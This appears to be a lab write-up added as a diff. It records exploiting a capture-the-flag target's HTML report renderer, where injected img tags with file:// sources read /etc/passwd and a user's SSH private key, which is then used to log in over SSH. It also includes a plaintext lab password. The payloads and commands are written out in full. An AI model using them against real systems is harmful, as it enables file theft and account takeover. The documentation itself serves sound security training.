@@ -1,0 +1,59 @@
+Embedded (HackSmarter Labs) — Redacted Evidence: Report File Disclosure and SSH Key
+====================================================================================
+
+Target: http://10.1.49.193:8080
+Source: lab console transcript, sanitized for public release.
+
+Authenticated as tommy
+----------------------
+$ curl -s -c tcookies.txt -D -o /dev/null \
+    -d 'username=tommy&password=cJ2yxWMs3XEHbO' \
+    http://10.1.49.193:8080/login
+HTTP/1.1 302 FOUND
+Location: /dashboard
+
+Dashboard exposes:
+  POST /dashboard/report  (field: report_html)
+  Security Status: MFA is Disabled
+
+Local file read via report renderer
+-----------------------------------
+Request 1 (validation):
+  POST /dashboard/report
+  report_html=<img src="file:///etc/passwd">
+
+Request 2 (SSH private key):
+  POST /dashboard/report
+  report_html=<img src="file:///home/tommy/.ssh/id_rsa">
+
+Response:
+HTTP/1.1 200 OK
+Content-Type: text/html; charset=utf-8
+Content-Length: 5705
+
+The response HTML contains the rendered file as a data URI:
+  <img src="data:image/...;base64,<REDACTED KEY MATERIAL>">
+
+Decoding the base64 payload produced 1,823 bytes starting with:
+  -----BEGIN OPENSSH PRIVATE KEY-----
+
+Private key handling
+--------------------
+- The decoded key was saved locally as key.raw with mode 600.
+- The key material, raw response and any private key file are NOT published
+  in this repository.
+- The key was used only against the in-scope lab target.
+
+SSH authentication
+------------------
+$ chmod 600 key.raw
+$ ssh -i key.raw -p 2222 -o StrictHostKeyChecking=no tommy@10.1.49.193 'id'
+uid=1000(tommy) gid=1000(tommy) groups=1000(tommy)
+
+Notes
+-----
+- The report renderer processes user-controlled HTML and resolves local
+  file:// image sources, exposing local files to the authenticated user.
+- Port 2222 runs the secondary OpenSSH service (OpenSSH 10.0p2 Debian) where
+  tommy's key authenticates.
+- Attacker VPN/tunnel address is redacted as <ATTACKER_IP>.
